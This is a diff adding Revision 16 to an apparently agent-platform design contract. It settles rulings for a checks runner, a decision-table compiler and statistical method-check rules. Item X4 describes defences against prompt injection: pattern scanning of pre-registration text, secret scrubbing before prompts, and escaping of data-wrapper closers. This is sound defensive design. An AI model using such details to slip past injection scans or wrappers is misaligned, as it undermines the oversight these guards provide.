@@ -3565,3 +3565,1707 @@ recheck (8e66c44). It left contract text to amend. Each item binds the packages 
 4. **What later packages inherit, added to Revision 13's list:** M5-2 reads the problem codes of item 2, never returns
    `unreviewed` from a check, and refuses a mismatched `check_id` (M5-F ruling 22). M5-3 settles item 2's S6 question. M5-4
    provides item 3's grounding runner; its failure kind is kept and its message scrubbed (item 1 (b)).
+
+## Revision 16 (2026-11-17): M5-2 and M5-3 design check, settled
+
+M5-2 (the checks runner and registry, M5a 6) and M5-3 (decision tables, method choice and the compiler, M5a 4.2 and 9) are
+settled before they are built. For each package a read-only design check compared M5a's frozen text, through Revision 15 and
+every revision that names the package, with the code at 06b29f4 (`m5/r` after M5-R's commits 1 and 2: `AttemptCalls`, the
+filter seam, acceptance, artifacts, dispatch and tie); two independent reviews (R1, run engine and contract; R2, security and
+data policy) judged every item and raised their own; a drafter wrote the rulings, and a judge per package recommended an option
+for each item left to the lead. The lead took every recommendation, M5-2 ruling 12 included, settled the cross-package
+conflicts and the M5-3 judge's open problems (X1 to X4; M5-3 rulings 5 and 22; the M5-2 judge's problems (a) and (b) are
+named residuals below), and amended M5-2 ruling 4 by the methodologist's verdict, which confirms the port and corrects its
+rules and tests (D1 to D12). A review of this revision (F1 to F8) is applied, and the lead ruled on B-80's platform
+half (M5-3 ruling 21), on ADR-0015, which the owner accepted (M5-3 ruling 22; 7.7 below), and on the delivery order. Each
+ruling binds the packages it names and supersedes the text it names. Line numbers are of 06b29f4 (wt_dc) unless a tree is
+named; `M5a.md:<n>` is a line of this file there and `M5b.md:<n>` of docs/contracts/M5b.md. Rulings are numbered within
+their package and cited as "M5-2 ruling 12"; N items are R1's and S items R2's, each package's own ("M5-2's S7"), and
+Revision 13's are named as Revision 13's. The probes ran in the shared venv (jsonschema 4.26.0, referencing 0.37.0,
+markdown-it-py 4.3.0, pydantic 2.14.2); no suite ran on these rulings. M5-R's commit 3 (7.5 on Revision 13 ruling 2's
+functions; Revision 13 rulings 7, 11 and 18; M5-1 rulings 4, 7 (b), 22 and 25; Revision 13's N6 pin check, N7 deviation
+half, S2 and S7) was built in wt_m5r on 06b29f4; the places that rested on Revision 13's text for it were checked against
+its code, and X4 records the result.
+
+### Across M5-2 and M5-3
+
+X1. **The lead's pre-step registers the platform ids, and M5-2 and M5-3 branch from it.** Binds the lead, M5-2 and M5-3.
+    Supersedes Revision 13's delivery order 3 (M5a.md:3336) and, for `catalogue.py`, 13's hand-offs (M5a.md:1248-1249).
+    - The pre-step (M5-2 ruling 1), not M5-2's first commit, registers the ids of 6.4 with their defaults (M5-2 ruling 5),
+      removes skills/stats.test_selection/checks/checks.yaml:38-43 (M5-2 ruling 4) and makes the edits of M3a's exact
+      `catalogue.checks` assertions in tests/plan/test_loader.py (M5-2's N1). M5-3 ruling 1 names the pre-step, and the
+      registration tests it lists are the pre-step's.
+    - M5-2 and M5-3 branch from the pre-step's commit and run in parallel.
+
+X2. **B-77 is split.** Binds M5-2, M5-3 and M5-7. Amends M5-1 ruling 27 (M5a.md:2585-2588).
+    - The run-time half, resolving `$prereg` arguments through the overlay, is M5-2's (M5-2 ruling 12).
+    - The content binding, each cookbook's pack-check argument bound to the pre-registered value instead of a `$params` value
+      (`stat.effect_ci_present`'s `alpha: $params.alpha`, cookbooks/stats/hypothesis_test.md:86), moves to M5b's list with
+      M5-7 as owner. It lands no later than M5-11, the package that wires pack checks in production (Revision 13 ruling 22);
+      until then an approved alpha deviation at T1 stays M5-1 ruling 27's named limitation. M5-3 takes no part of B-77
+      (M5-3's N2). The content binding has no M5a test (no pack check runs in M5a); the run-time half's test is
+      M5-2 ruling 12's.
+
+X3. **`plan/catalogue.py` keeps one owner, the pre-step.** Binds the lead, M5-2 and M5-3. M5-3 ruling 2 declares no schema
+    id for the outputs only the runtime writes and adds no catalogue constant, so the pre-step adds nothing for it; the
+    pre-step's registration and L014 rule (M5-2 ruling 5) are the only M5a edits of `plan/catalogue.py`, and M5-2 makes none.
+
+### M5-R's commit 3, checked against its code (X4)
+
+X4. **M5-R's commit 3, checked against its code: the errata.** Binds the lead, M5-R, M5-2 and M5-3. The check read commit 3
+    in wt_m5r (committed as 2cbdc4e on 06b29f4, DECISIONS L-116; the tree the check read) and ran nothing; the `runtime.py`
+    and test lines below are that tree's. Commit 3 touches only `engine/runtime.py` and its two test files, as the
+    pre-step's Base assumes: in wt_m5r, `git show --stat 2cbdc4e` lists `src/ds_agents/engine/runtime.py`,
+    `tests/engine/test_runtime_m5.py` and `tests/engine/test_runtime_m5_injection.py`. The `tie` `change` case of
+    test_runtime_m5.py (M5-3 ruling 4) came with commit 2
+    (8e66c44): commit 3's diff has no `tie` line. Every place this revision marked for the check is settled in its own text
+    (M5-2 rulings 4, 12 and 18; M5-3 ruling 4 and S2; the pre-step's Base; the follow-up's line map and its sections 2, 4
+    and 5), and commit 3 holds what each assumes. The check adds one rule, to M5-2 ruling 18: its builder takes only the
+    checked attempt's gates, since neither `core.gates` nor `GatePayload` names the attempt.
+    - The implementer's readings, adopted:
+      - (a) A pre-registration value that matches two `INJECTION_PATTERNS` gives two `security.injection_suspect` events,
+        each with `source` and `tool` `prereg`; both sections are scanned as one text. `loop()` scans `_prereg_sections`'
+        raw text once (runtime.py:1522-1524), and `suspect()` appends one event per matching pattern (:1846-1852);
+        tests/engine/test_runtime_m5_injection.py:561-579.
+      - (b) `pinned_text(plan, folder, '', 'protocol')` checks `digest([PROTOCOL_TEXT, NATIVE_PROTOCOL_TEXT])` against the
+        pin and returns None (:800-810); the protocol text a step is sent comes from code (`build_system`, :840).
+      - (c) The scan of a `prereg.deviate` result has `tool` `prereg.deviate` and no `source` (:1929-1930).
+      - (d) `DeviateArgs` refuses `bad_args` when the raw or the scrubbed `jcs` of `proposed` is over 500 bytes (:390-394),
+        and `deviate` cuts the scrubbed `reason` to 500 (:1893): the bounds `plan.deviation` keeps
+        (events/models.py:433-447).
+      - (f) Every string value of `proposed` is scrubbed (`redact.scrub`, :1893) before the overlay, the payload, the
+        `DeviationRef` and the result text. `redact.scrub` leaves object keys as they are (redact.py:109-118), so the last
+        fix round refuses a `proposed` whose object key holds a secret: `DeviateArgs` walks every key (`_keys`, :374-382)
+        after its size checks (:395-396), and `check_call` refuses the call `bad_args` with
+        `tool prereg.deviate: proposed: Value error, an object key holds a secret`, opening no gate
+        (test_runtime_m5_injection.py:667-676).
+      - (g) A grounded role's Noetrix knowledge call (`ground`, :1456-1493) precedes `charter_text`'s pin check
+        (:1506-1508): it is not a model call, and Revision 13 ruling 7 asks for the check before the first model call.
+      - (h) `RuntimeDeps.gate_policy` (7.1, M5a.md:596-598) is still absent (:357-371), outside commit 3's list
+        (M5a.md:3334). It moves to M5b, which adds it with the only code that sets and reads it, `serve()`'s
+        `dataclasses.replace` and intake's T2 branch (M5b.md:116, :128-134); no M5a package adds it (the lead's ruling; the
+        named residuals below).
+      - (i) A continuation's digest prints `Deviations decided:` and then one `- <wrapped result text>` line per decision,
+        approved or rejected, in decision order, after `Open questions` and before `Continue from here; ...`; with no
+        decision it keeps 06b29f4's bytes (`progress_digest`, :916-932; `deviation_texts`, :1119 and :1932;
+        tests/engine/test_runtime_m5.py:1908-1929).
+      - (j) The fixed refusal texts, in order, each a journaled `bad_args` that opens no gate (:1894-1910):
+        `prereg.deviate: the plan has no pre-registration`; `prereg.deviate: the step is not confirmatory`;
+        `prereg.deviate: a tool step cannot ask for a deviation`, which a fix round adds as a seventh step of Revision 13's
+        S7 order, after the confirmatory check and before membership, since no model reads a tool step's answer;
+        `not a deviable path`; `already_decided: <field>`; `str(DeviationError)`. `check_call`'s refusals, `DeviateArgs`'
+        among them, come before these, and the tool-call budget and the gate after them (:1911-1921);
+        test_runtime_m5.py:1814-1841 and :1875-1890.
+      - (k) A journaled refusal row keeps the raw call args as its request (`journal_refusal`, :1682-1693), as every M3b-D4
+        refusal does. The journal stores `jcs(scrub(request))` (engine/substrate_reconciler.py:625) and `scrub` keeps keys,
+        so (f)'s refused key stays in that row's request blob, as such a key does in any journaled request; the
+        `tool.refused` event and the text the model reads hold none of it.
+    - A fix round's byte change. `_neutral` escapes the closer's slash (`_CLOSER`, :215; :477-480): `</data` still becomes
+      `<\/data`, and `< /data` becomes `< \/data` where 06b29f4 wrote `<\ /data`, an escape JSON does not allow. A wrapped
+      text changes only where a closer has whitespace between `<` and `/`, and no attempt re-drives across the change: the
+      check stack takes the train in one drained deploy (M5a.md:3341-3343).
+    - The pre-registration sections are scrubbed before they are neutralised (the last fix round): `build_contract` appends
+      `_neutral(scrub_text(prereg))` (:910), so a secret in a locked value never reaches a prompt
+      (test_runtime_m5_injection.py:648-664). `loop()`'s injection scan stays on the raw text (:1522-1524). The lead accepts
+      that `build_contract` reads the process's secret set through `scrub_text` (redact.py:97-103), which qualifies Revision
+      13 ruling 11's word 'pure' (M5a.md:2852; no other I/O, no engine import): it is pure for a given secret set, as every
+      scrubbed prompt text is. The security recheck's E501 fix is applied: :910's trailing comment now reads
+      `# S2: a locked value can be a step's output; scrubbed, then neutralised`, within ruff's 130 characters.
+    - Backlog B-87, **step keys and the pre-registration sections** (the lead's call). `plan/canonical.step_key` folds the
+      pre-registration only for a confirmatory step (plan/canonical.py:210-211), while Revision 13 ruling 11 and M5-1
+      ruling 22 send both sections to a non-confirmatory step that carries `stat.prereg_followed` or
+      `report.prereg_adherence` (`_prereg_sections`, :858-875). An attempt whose key is unchanged survives a new revision
+      (engine/schedule.py:453-457), so such a step that runs before the lock step keeps outputs built on the unlocked
+      block. No shipped cookbook's own plan holds one: stage 6 appends `stat.prereg_followed` only to confirmatory steps
+      (M5a.md:204-206), and each authored `report.prereg_adherence` is on a reporter downstream of its cookbook's lock step
+      (stats/ab_test.md:130-145, ml/tabular_classification.md:189-200, ts/forecast_univariate.md:131-142); a joined plan can
+      hold one (`ab_test`'s design-mode `memo` beside another cookbook's confirmatory block). Folding the block in for those
+      steps changes step keys and golden digests.
+    - The security recheck of the last fix round found four low residuals, none blocking; they are B-89, the lead's one
+      security commit after M5-3 merges and before M6 starts (the backlog below).
+
+### M5-2
+
+These rulings settle M5-2, the checks package of M5a 6. The design check found 18 misfits (3 blockers, 7 majors, 8 minors) and
+8 open questions; both reviews found all 26 real, so **not a misfit:** none. R1 raised N1 to N6 and R2 raised S1 to S7; N6,
+which R2 raised too, is part of ruling 9.
+
+1. **A lead pre-step lands the content, fixture, golden and shared-module edits before M5-2 and M5-3 branch** (OQ2; who lands
+   M5-2-01, -02, -03 and -11). Binds the lead, M5-2 and M5-3. Supersedes M5-D5's last clause (M5a.md:33) and M5b.md:337 for
+   the three packs of ruling 2 (M5-7 keeps the rest of its `CheckEntry` work), and 13's M5-2 Owns cell (M5a.md:1238) for what
+   the pre-step takes.
+   - Why: M5b gives these fixes to M5-7, which depends on M5-2 closed (M5b.md:592), while stage 2a runs
+     `stats.hypothesis_test` live on the train tree (M5a.md:3337-3340); a validator that lands first leaves three shipped
+     packs out (ruling 2) and turns M3a's loader, compiler and cookbook-cli suites red (ruling 3).
+   - One commit on M5-R's follow-up commit, after commit 3, as the ruling-2 pre-step 51cb988 was (**The delivery order**). It
+     holds rulings 2 and 3, ruling 4's entry removal, ruling 5's registration, defaults and three schemas, ruling 19's two
+     functions, N1's test edits, the moves of the `math.verify` test literals (ruling 2 (b)) and M5-3 ruling 1's registration
+     tests (X1). The pre-step takes the `skills/**`, `cookbooks/math/derive_verify.md` and fixture lines from M5-7, as
+     Revision 5's lead ruling (1) handed grant lines to W0c (M5a.md:1556-1560).
+   - Acceptance: the commit is green with no assertion weakened (`tests/plan`, `tests/test_cookbook_content.py`,
+     `tests/test_cli_cookbook.py`, `tests/test_checks_models_w0c.py` and the edited packs' own tests under `skills/`); each
+     moved assertion keeps its intent; each moved golden is reviewed in the diff.
+
+2. **The shipped packs load under the frozen entry format** (M5-2-01; blocker). Binds the lead (ruling 1) and M5-2.
+   - Once `plan/skills.py` validates entries as frozen, and any issue leaves a pack out whole (plan/skills.py:287-288,
+     plan/catalogue.py:73-77), three packs fail: `stats.test_selection` (three `kind: estimator` entries with no citation,
+     checks.yaml:14-31), `math.verify` (binds `$params.n_points` and `$params.claims`, which BIND refuses, M5a.md:304) and
+     `ml.validation_design` (`$` in both `skip_when` lines, checks.yaml:10 and :29; :10 also reads `artifact.split_spec`,
+     which the floor rule refuses, M5a.md:319-321). `stats.hypothesis_test`, `stats.ab_test` and `math.derive_verify` would
+     stop compiling.
+   - (a) `stats.test_selection`: a citation on each of the three estimators; `seed: "$run.seed"` (checks.yaml:29) moves from
+     `args` to `binds`, since an `args` default is a literal and 6.2 resolves only bindings.
+   - (b) `math.verify` binds `n_points: "$args.n_points"` and `claims: "$args.claims"`, the stats packs' own pattern
+     (stats.test_selection checks.yaml:34). The entry at `cookbooks/math/derive_verify.md:38` gains
+     `args: {n_points: $params.n_points, claims: $params.claims}`, with a patch version (1.4.1) and a changelog line. BIND is
+     not widened: `plan.params` is keyed by cookbook id (plan/compiler.py:1372), so a bare `$params` has no run-time meaning.
+     The pack's tests assert the old literals at skills/math.verify/checks/test_math_fixes.py:72-73 (`claims`) and :243
+     (`n_points`); the pre-step moves both, keeping their intent (the check reads the values the plan gate froze): each then
+     asserts the pack's `$args` binding and the cookbook entry's `$params` argument together.
+   - (c) `ml.validation_design`: `leak.temporal_split`'s `skip_when` becomes Revision 3's
+     `args.time_column is null and artifact.profile.time_index.present == false` (M5a.md:331-332), and
+     `leak.feature_after_label`'s becomes `args.label_time_column is null`. This is safe before M5-7p: a profile path that
+     does not resolve makes a floor check run (M5a.md:328-331).
+   - (d) No `SKILL.md` change and no pack version bump: the pack digests move through `checks.yaml` alone, and a plan pins a
+     pack by `(pack, digest)` only (plan/compiler.py:1365). A pack's version is line 3 of its `SKILL.md` front matter
+     (`skills/*/SKILL.md:3`), which `skill_bodies` sends whole (runtime.py:1195-1206, :744-754), so a bump would change the
+     analyst's system prompt; and
+     `math.derive_verify` has no live gate before the owner's stack (M5a.md:3117-3119).
+   - Acceptance (M5-2): the real tree's catalogue holds no L014 or L006 issue from a `checks.yaml`, and these pass unchanged:
+     `tests/plan/test_catalogue_real_tree.py` (as the pre-step leaves it), `tests/test_cookbook_content.py`,
+     `tests/plan/test_loader.py:2945-2964` and `:3230-3242`.
+
+3. **The fixture packs follow the format; M5-2 owns only the test lines its loader moves** (M5-2-02; blocker). Binds the lead
+   (ruling 1), M5-2 and M5-3. Supersedes 4.2's "M3a's `compile.v1.json` T1 cases stay byte-equal" (M5a.md:188) and 13's
+   M5-3 acceptance "M3a's compile goldens unchanged except the five T2 `compiled` digests" (M5a.md:1239) for the digests the
+   pre-step moves (`db_t1` and `db_t1_tie` among them: a db plan pins `cmp.core`, tests/plan/test_compiler.py:663).
+   - The three fixture registries have no citation, and each `checks/` holds only `checks.yaml` (git ls-files): under
+     `tests/fixtures/cookbooks/`, `basic/skills/demo.picking` (checks.yaml:2-12), `compile/skills/cmp.core` (:2-11) and
+     `cookbook_cli/skills/cli.pick` (:2-3).
+   - The pre-step: a citation on every fixture entry; stub modules `checks/demo.py`, `checks/cmp.py` and `checks/cli.py` that
+     define the named functions; `COVERED` (tests/plan/test_loader.py:2208-2215) gains `checks/demo.py`, since the digest
+     golden's pack files are exactly the basic fixture's `COVERED` files (:3277-3280);
+     `contracts/golden/content_digests.v1.json`'s pack case recomputed independently, as M3a did; and
+     `contracts/golden/compile.v1.json` regenerated once with zero status changes and only digests moved, each reviewed. Any
+     other golden or test literal these bytes move is listed in the commit.
+   - M5-3 branches after the pre-step, so its own regeneration moves only its T2 digests, and no golden is edited by two
+     packages at once (`compile.v1.json` is M5-3's, M5a.md:1239).
+   - M5-2's Owns gains the lines its loader change moves: tests/plan/test_loader.py:2295-2299 and :3041-3043 (as 06b29f4
+     numbers them), where each `CheckInfo` gains its `entry=`, and N2's lines. `CheckInfo` keeps `on_fail_default` and
+     `blocking_default` as read from the YAML, None when absent (:2297 pins None; plan/compiler.py:694-698 compiles None and
+     `retry`/true alike).
+   - Tests: M3a's loader, compiler and cookbook-cli suites pass after the pre-step; after M5-2, only the listed lines differ.
+
+4. **`stat.method_matches_choice` is the platform's and gains the pack function's evidence rules** (M5-2-03 and OQ1;
+   blocker). Binds the lead (ruling 1), M5-2 and the methodologist. Amends 6.4's row (M5a.md:387), as the methodologist
+   amended this ruling (D1 to D12).
+   - `skills/stats.test_selection/checks/checks.yaml:38-43` declares this platform id (checks/models.py:44-48), and 6.4
+     answers that by leaving the whole pack out with L014 (M5a.md:362-364). The pack function (hypothesis_checks.py:233;
+     `NOT_RUN` :20, `FALLBACK` :21, `CONSTANT_SAMPLE_TESTS` :56, `NULL_VALUE_TESTS` :58) holds evidence rules that 6.4's row
+     lacks, and the cookbook promises them under this id (cookbooks/stats/hypothesis_test.md:163, :179-182). As frozen, the
+     row passes a result turned into "no test" by choice, a fallback with no reason and a wrong or missing null value.
+   - The pre-step removes the entry from `checks.yaml`. The function stays: `test_hypothesis_checks.py:11` imports it.
+   - 6.4's row gains that function's evidence rules, for every choice.
+     - P is `overlay(ctx.plan.preregistration, deviations)`; a `DeviationError` gives `error`, and with no
+       pre-registration no deviation applies. A family deviation applies when a hypothesis whose `family` in
+       `ctx.plan.preregistration` is `selected.test`, or on a tie `chosen` when it is set, has another `family` in P. Both
+       are read because M3a's T1 tie record keeps `selected.test` `tie` beside `chosen` (M5a.md:900) and 9.1's `resolved`
+       sets it to `chosen` (M5a.md:887-893). Two that apply with different P families give `error`.
+     - E, the expected test: the P `family` of the applying deviation; else, on a tie, `chosen` when it is not null; else
+       `selected.test` (`tie` on a tie row).
+     - A tie is open when E is `tie`, as it is when `chosen` is null and no family deviation applies; every other tie is
+       settled, a tie settled only by a family deviation included.
+     - F, the fallback: absent on a tie, or when `selected.fallback` is missing, `none` or `*`; otherwise `selected.fallback`.
+     - Allowed `method_used`: `none` on an open tie; `none` or E on a settled tie; otherwise `none`, E or F.
+     - `none` needs a `not_run_reason` in NOT_RUN:
+       - on an open tie it is `tie`, and `tie` is no reason on any other choice;
+       - `constant_sample` only when E is in CONSTANT_SAMPLE_TESTS, with a `constant_value` that is a JSON number (never
+         a boolean);
+       - `non_finite_no_fallback` never when E is in CONSTANT_SAMPLE_TESTS and F is absent, never when E or F is
+         `brunner_munzel_studentized_permutation` (its statistic is mapped finite, so it always runs), never when E is in
+         ESTIMATE_ONLY (:64; those options compute no statistic), and only with `primary_statistic` present and null (and,
+         when F exists, `fallback_statistic` present and null).
+     - F, when it differs from E, needs a `fallback_reason` in FALLBACK:
+       - `non_finite_statistic` with `primary_statistic` present and null;
+       - `zero_arm_total` only when `selected.effect_size` is `rate_ratio`, with a value of the object `arm_totals` that is
+         the number 0 (`false` is no number, and a zero in `n` does not count).
+     - On a settled tie whose `method_used` is E and E is in NULL_VALUE_TESTS, the expected null is
+       `overlay(ctx.plan.preregistration, deviations).locked["null_value"]` when the block locks `null_value`, else
+       `args.null_value`. A null expected value, or one not jcs-equal to `result.null_value`, fails.
+     - The check judges, in ruling 22's order, every authored `result.json` output that is an object with a top-level
+       `method_used`, and passes only when each one passes (the message names the first failure); it fails when none
+       carries one.
+     - E prints bare only as a pinned-table literal; when it comes from a deviation's `proposed` it is written with
+       `json.dumps` (M5-F ruling 18).
+   - Every ported failure is a message template: a cell- or model-written string is `json.dumps` after a non-word character
+     (M5-F ruling 18 and its erratum, M5a.md:2149-2158, :3421-3424), and values go to `details`. Under `cloud_ok` a platform
+     message passes `scrub_values` only (policy/data_policy.py:802-805).
+   - Tests (`tests/checks/test_platform_method.py`): the pack function, loaded by path, and the platform check give the same
+     status on every `method_matches_choice` case of `test_hypothesis_checks.py`, with:
+     - each choice completed to a valid `MethodChoice`, with `tie`, `chosen` and `selected` unchanged;
+     - each non-finite float written as null;
+     - the fixture plan locking `null_value` equal to the case's argument;
+     - one listed exception, :138 (`zero_arm_total` on a `mean_difference` row), where the platform fails and the pack
+       function passes (docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:74, the run named below; the platform's side
+       waits for M5-2).
+     Platform-only cases: G-A to G-M, D3's case, D4's two cases, D5's pair, raw NaN bytes giving `error`, and M5-F ruling 18's
+     planted-value test over the new templates.
+   - The platform-only cases (rows of test_selector.csv; a result lists only the fields that matter). Every pack status
+     stated below was run on 2026-11-17 by `docs/contracts/evidence/M5a-rev16/run_rev16_checks.py`;
+     `docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:<n>` names the lines of a case. The script builds each record
+     with `evaluate_table` on inputs that reach the row (asserted), completes it to a valid `MethodChoice` and calls
+     hypothesis_checks.py's function, loaded by path from wt_m5r, whose `skills/` is 06b29f4's (X4). A tie record keeps the
+     row's fallback cell `*` (tables.py:322-326; in `selected`, `resolved` changes only the key that holds `tie`,
+     M5a.md:887-893), which the pack function reads as a fallback (hypothesis_checks.py:253) and F does not; G-A, G-B and
+     G-J turn on that.
+     - G-A: `cont1` resolved to `one_sample_t` (its fallback cell `*`); result `{method_used: none, not_run_reason:
+       non_finite_no_fallback, primary_statistic: null, fallback_statistic: null}`: fails (run: the pack function passes it,
+       in M3a's T1 record and in `resolved`'s form, docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:52-53).
+     - G-B: `ord_tie` resolved to `sign_test`; result `{method_used: none, not_run_reason: non_finite_no_fallback,
+       primary_statistic: null}`: passes, since a tie has no fallback (run: the pack function fails it, asking for the
+       fallback's `fallback_statistic`, docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:55;
+       hypothesis_checks.py:279-280).
+     - G-C: `contk` (`welch_anova`, fallback `kruskal_wallis`); result `{method_used: kruskal_wallis, fallback_reason:
+       zero_arm_total, arm_totals: {a: 0, b: 3.2, c: 1.1}}`: fails (run: the pack function passes it,
+       docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:56-57).
+     - G-D: `ord2` (`brunner_munzel`, fallback `brunner_munzel_studentized_permutation`); a result that runs the fallback with
+       `fallback_reason: non_finite_statistic` and `primary_statistic: "2.1"`: fails (run: the pack function passes it,
+       docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:58-59, since a string is not finite to it,
+       hypothesis_checks.py:92-93).
+     - D3: the `paired_const12` golden's plan (`paired_t`) with an approved `hypotheses.H1.family` deviation to
+       `wilcoxon_signed_rank`; result `{method_used: none, not_run_reason: constant_sample, constant_value: 1.0}`: fails;
+       `{method_used: wilcoxon_signed_rank}` passes and `{method_used: paired_t}` fails (the row's test is no longer E).
+     - D4: `tie_owner_chooses` at T2 with an approved `locked.null_value` deviation from 0.5 to 0.6 and result `null_value`
+       0.6: passes; the same plan with `params.null_value` null, an approved `locked.null_value` of 0.5 and result
+       `null_value` 0.5: passes.
+     - D5: `ord_tie` at T1 left open (`chosen` null, H1's locked `family` `tie`) with `params.null_value` 3 and an approved
+       `hypotheses.H1.family` deviation to `sign_test`; result `{method_used: sign_test, null_value: 3}`: passes; the same plan
+       with result `{method_used: none, not_run_reason: tie}`: fails.
+     - G-E (a tie settled only by a family deviation): `default` (a tie; options `{welch_t, mann_whitney_u,
+       permutation_test}`; fallback `*`), `chosen` null, H1's locked `family` `tie`, an approved `hypotheses.H1.family`
+       deviation to `welch_t`: `{method_used: welch_t}` passes; `{method_used: mann_whitney_u}` fails (an option, not E),
+       also with `fallback_reason: non_finite_statistic` and `primary_statistic: null` (a tie has no fallback);
+       `{method_used: none, not_run_reason: tie}` fails (the tie is settled); `{method_used: none, not_run_reason:
+       constant_sample, constant_value: 2.0}` passes (E is `welch_t`). On `bin_tie` deviated to `binomial_test` with
+       `locked.null_value` 0.5, result `null_value` 0.5 passes and 0.3 fails.
+     - G-F (an open tie): the same `default` record with no deviation, and again with only an approved
+       `hypotheses.H1.alpha` deviation (0.05 to 0.1): `{method_used: none, not_run_reason: tie}` passes and
+       `{method_used: welch_t}` fails, both times; `{method_used: none, not_run_reason: non_finite_no_fallback,
+       primary_statistic: null}` fails (run: the pack function fails it too,
+       docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:62; it takes no deviations, so one call stands for both records).
+     - G-G (both record shapes): `bin_tie` with `chosen` `binomial_test`, `selected.test` `tie` and H1's locked `family`
+       `tie` (M3a's T1 record), an approved family deviation to `wilson_interval_only`: `{method_used:
+       wilson_interval_only}` passes and `{method_used: binomial_test, null_value: 0.5}` fails; the same statuses in
+       `resolved`'s form (`selected.test` and the locked `family` both `binomial_test`).
+     - G-H: a `cont2` record under a block with H1 `family` `welch_t` and H2 `family` `brunner_munzel`, only
+       `hypotheses.H2.family` deviated: `{method_used: welch_t}` passes. H1 and H2 both `welch_t`, deviated to
+       `student_t` and to `mann_whitney_u`: `error`. A `DeviationRef` that `overlay` refuses: `error`.
+     - G-I: `cont2_tiny_skew` and `ord2_small` (`brunner_munzel_studentized_permutation`, fallback `none`):
+       `{method_used: none, not_run_reason: non_finite_no_fallback, primary_statistic: null}` fails (run: the pack function
+       passes it on both rows, docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:63-64, since its permutation guard reads
+       only the fallback, hypothesis_checks.py:275).
+     - G-J: `bin_tie` with `chosen` `wilson_interval_only`: `{method_used: none, not_run_reason: non_finite_no_fallback,
+       primary_statistic: null, fallback_statistic: null}` fails (run: the pack function passes it,
+       docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:67). Without `fallback_statistic` the pack function fails it
+       too, in M3a's T1 record and in `resolved`'s form (docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:65-66), since
+       it reads the row's `*` as a fallback (hypothesis_checks.py:279-280); on the test file's tie record, which has no
+       `fallback` key (test_hypothesis_checks.py:32), it passes (docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:68).
+     - G-K: on `cont2`, `{method_used: none, not_run_reason: constant_sample, constant_value: true}` fails (run: the pack
+       function fails it too, docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:69-70). On `count` (`quasi_poisson_glm`,
+       fallback `poisson_exact_test`, `rate_ratio`), a `poisson_exact_test` run with `fallback_reason: zero_arm_total` fails
+       with `arm_totals: {a: false, b: 4}` and with only `n: {a: 0, b: 5}`, and passes with `arm_totals: {a: 0, b: 4}` (run:
+       the pack function passes all three, docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:71-73, since its
+       `_zero_total` reads `n` too and takes `false` for 0, as Python's `False == 0`, hypothesis_checks.py:229-230).
+     - G-L: a block that does not lock `null_value`, `args.null_value` 0.5 and `bin_tie` resolved to `binomial_test`:
+       result `null_value` 0.5 passes and 0.3 fails; with the block locking 0.5 and `args.null_value` 0.3, 0.5 passes.
+     - G-M: a step whose only authored `result.json` has no `method_used` fails; with two authored `result.json`
+       outputs, the first without `method_used` and the second a passing run, it passes; with both carrying one,
+       `welch_t` then `mann_whitney_u` on `cont2`, it fails.
+     The unit tests build the `DeviationRef`s directly. End to end, commit 3's 7.5 fills `PlatformInputs.deviations`: an
+     owner-approved `prereg.deviate` of `hypotheses.H1.family` (D3) or `locked.null_value` (D4) from the confirmatory
+     `analyze` step, hypothesis_test's lock step (cookbooks/stats/hypothesis_test.md:71-85), each path a `deviation_paths`
+     member once it holds no `$steps` reference (checks/models.py:92-102), becomes an approved `DeviationRef`
+     (runtime.py:1905-1928 of commit 3's tree), and `run_checks` passes the attempt's approved refs as `deviations=`
+     (:2265-2266), which M5-2's runner hands on.
+   - There is no new pack id: one could not read approved deviations (BIND, M5a.md:304) and would change two stable
+     cookbooks, the statistics charter and the 34 goldens that name this id, which the port leaves unchanged with M4b and
+     tests/test_cookbook_content.py:247-255. The port holds wherever the runner runs, with no kernel; in M5a that is hermetic
+     tests, since production wires no `deps.checks` (M5a.md:3345-3350). The methodologist reviews the ported rules in M5-2's
+     review.
+
+5. **Where the platform ids and their defaults live** (OQ3 and M5-2-13). Binds the lead, M5-2 and M5-3. Amends 13's M5-2 Owns
+   cell (M5a.md:1238).
+   - V009 is only "id not in `catalogue.checks`" (plan/validator.py:255-258), and M5-3's stage 6 appends
+     `stat.prereg_followed` (M5a.md:204-207), so every compile that appends it is V009 on a catalogue without the ids.
+     `contracts/` holds none of the four M5-2 schemas (git grep).
+   - The pre-step (ruling 1) adds to `checks/models.py` (pure) a mapping from each id of 6.4's table to its `on_fail_default`
+     and `blocking_default` (gate, true: `report.prereg_adherence`, `schema.scheme_matches_choice`, `stat.prereg_followed`;
+     warn, false: `repro.seeded`; retry, true: the other nine), with a test that its keys equal `PLATFORM_CHECK_IDS`. It
+     registers each id in `plan/catalogue.py` as `CheckInfo(id, pack="platform", ...)` and leaves out with L014 a loaded
+     pack that declares one (M5a.md:362-364), changing N1's test lines with it. It generates
+     `contracts/schemas/check_result.v1.json`, `checks_report.v1.json` and `step_claims.v1.json` from W0c's models,
+     byte-tested as tests/plan/test_schemas.py:39-52 does. M5-2 keeps `PLATFORM_CHECKS` and `check_entry.v1.json`.
+   - `plan/catalogue.py` imports only that pure module, never an `engine` one, because runtime.py:131 imports
+     `plan.catalogue`. Section 3's `checks.CheckRunner` is `checks/runner.py`; `checks/__init__.py` stays W0c's empty file
+     (tests/test_checks_models_w0c.py:204-208 imports it through `checks.models` and forbids `engine` modules).
+   - Registering the ids clears `db.select_engine`'s V009s (its four acceptance ids are platform ids, select_engine.md:62,
+     :78-80); its V011 and V012 stay, M5-7's under B-80 (nobody has compiled it with the ids registered).
+   - Tests: a fresh interpreter imports `plan.catalogue` first, then `engine.runtime`; `PLATFORM_CHECKS`' keys, the defaults'
+     keys and `PLATFORM_CHECK_IDS` are equal.
+   - The pre-step registers so that M5-2 and M5-3 stay parallel, no file or golden has two owners, and M5-3 never works on a
+     tree where its stage-6 entry is V009.
+
